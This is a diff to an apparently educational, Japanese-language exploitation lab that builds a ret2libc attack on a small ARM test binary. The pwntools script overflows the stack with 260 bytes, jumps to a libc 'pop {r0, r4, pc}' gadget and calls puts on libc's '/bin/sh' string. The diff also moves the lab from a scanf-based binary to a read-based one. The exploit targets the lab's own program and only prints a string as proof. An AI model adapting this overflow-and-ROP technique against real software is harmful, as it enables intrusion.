@@ -3,6 +3,10 @@
 Lv3 では「スタック上のコードを走らせる」形が NX で止まった。ここではスタックを
 実行せず、**libc の中の命令**へ戻す（ret2libc）。
 
+- 題材: `hello_armhf_read`（入力が `read(2)`）。`scanf("%s")` 版だと libc のアドレスに
+  空白バイト（0x0a / 0x0c など）が入った環境で入力が切れる —— CI のランナーでは
+  libc base が `0x41050000` になり、`puts` の下位バイトが 0x0a になった（実測）。
+  `read` なら生バイトをそのまま置ける。フレームが 4 バイトずれるので `OFF_PC_READ` を使う
 - ガジェット: libc 内の `pop {r0, r4, pc}`（オフセット `0x723f4`。実行時に libc から探す）
 - 呼ぶ関数: `puts` に libc 内の `/bin/sh` のアドレスを渡す → `/bin/sh` が出力される
 - 証拠: 出力に `/bin/sh` が出ること。**ペイロードには文字列を入れていない**
@@ -38,8 +42,8 @@ def run() -> bool:
         log.failure("libc に /bin/sh が無い")
         return False
 
-    io = spawn("hello_armhf_nx")
-    base = libc_base(io.pid)
+    io = spawn("hello_armhf_read")
+    base = libc_base(io.pid)  # 起動直後は maps がまだ空のことがあるのでリトライ込み
     gadget, sh, puts = base + gadget_off, base + sh_off, base + puts_off
     log.info(f"libc base = {base:#x} gadget = {gadget:#x} puts = {puts:#x} /bin/sh = {sh:#x}")
 
@@ -51,7 +55,7 @@ def run() -> bool:
 
     # 260 バイトで lr を奪い、libc の pop {r0, r4, pc} へ。
     #   r0 = /bin/sh, r4 = 0, pc = puts
-    payload = flat(b"A" * OFF_PC, p32(gadget), p32(sh), p32(0), p32(puts))
+    payload = flat(b"A" * OFF_PC_READ, p32(gadget), p32(sh), p32(0), p32(puts))
     io.sendline(payload)
     io.shutdown("send")
     out = io.recvall(timeout=8)
